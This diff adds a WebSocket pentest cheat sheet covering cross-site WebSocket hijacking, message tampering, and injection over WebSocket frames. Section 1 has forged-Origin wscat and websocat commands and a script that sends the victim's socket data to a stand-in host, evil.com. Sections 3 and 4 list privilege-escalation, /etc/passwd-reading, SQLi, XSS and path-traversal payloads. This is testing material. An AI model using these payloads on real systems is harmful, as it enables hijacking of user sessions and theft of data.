@@ -1,0 +1,47 @@
+# WebSocket Security — CSWSH, message tampering, injection over WS
+# Endpoints: ws:// wss:// — often /ws /socket.io /cable /graphql (subscriptions).
+# Tools: wscat, websocat, Burp (WebSocket history + repeater). Authorized targets only.
+
+# ── 1. Cross-Site WebSocket Hijacking (CSWSH) ─────────────────────────────────
+# If the WS handshake authenticates via COOKIE and does NOT validate Origin, any
+# site can open an authenticated socket as the victim.
+# Test the handshake with a forged Origin:
+wscat -c "wss://target.com/ws" -H "Origin: https://evil.com"
+websocat -H="Origin: https://evil.com" "wss://target.com/ws"
+# Accepted + returns the victim's data = CSWSH. PoC (host on evil.com):
+<script>
+var ws = new WebSocket("wss://target.com/ws");          // cookies sent automatically
+ws.onopen = () => ws.send('{"action":"getMessages"}');
+ws.onmessage = e => fetch("https://evil.com/?d="+btoa(e.data));
+</script>
+
+# ── 2. Missing Origin check → read + act as victim ────────────────────────────
+# Enumerate what the socket accepts and whether it honors the victim's session.
+
+# ── 3. Message tampering (authz / IDOR over WS) ───────────────────────────────
+# WS messages often skip the per-message authz the REST API has:
+{"action":"getUser","id":1002}          # other user
+{"action":"updateRole","user":"me","role":"admin"}
+{"type":"subscribe","channel":"admin"}
+{"op":"read","resource":"/etc/passwd"}
+
+# ── 4. Injection inside WS payloads ───────────────────────────────────────────
+# WS frames hit the same backends — reuse SQLi/NoSQLi/XSS/cmd payloads in fields:
+{"search":"' OR SLEEP(5)-- "}
+{"msg":"<img src=x onerror=alert(1)>"}      # stored → XSS when rendered to others
+{"id":"../../../../etc/passwd"}             # path traversal
+
+# ── 5. Handshake smuggling / auth token in URL ────────────────────────────────
+# Token in the ws URL (?token=) leaks via logs/Referer; replay old tokens.
+# Try connecting with no auth, expired token, another user's token.
+
+# ── 6. socket.io / SignalR / ActionCable specifics ────────────────────────────
+# socket.io: /socket.io/?EIO=4&transport=polling first; enumerate events.
+# Namespaces/rooms that skip authz; "join" arbitrary rooms.
+
+# ── 7. DoS / resource ─────────────────────────────────────────────────────────
+# Unbounded message size, subscription floods, no rate limit on events.
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# CSWSH: show the off-origin page reading the victim's socket data. Tampering:
+# show cross-user read/write over WS. Include the handshake (headers) + frames.
